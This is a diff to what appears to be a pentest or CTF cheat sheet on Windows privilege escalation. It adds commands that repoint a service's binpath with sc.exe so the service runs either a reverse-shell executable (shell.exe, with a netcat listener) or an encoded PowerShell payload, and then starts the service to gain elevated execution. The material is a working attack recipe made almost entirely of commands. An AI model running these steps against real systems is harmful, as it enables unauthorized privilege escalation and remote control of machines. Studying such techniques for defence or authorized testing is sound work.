@@ -158,8 +158,16 @@ whoami /priv
 
 # Check binpath of the service to run reverse shell and start the service we found. 
 sc.exe config $USER binpath="C:\Windows\System32\cmd.exe /c C:\ProgramData\shell.exe"
-
 # upload shell.exe and listen with netcat. 
+sc.exe start $USER
+
+OR
+sc.exe config $USER binpath="C:\Windows\System32\cmd.exe /c powershell -e base64"
+# Then
+sc.exe start $USER
+
+
+
 ```
 ---
 
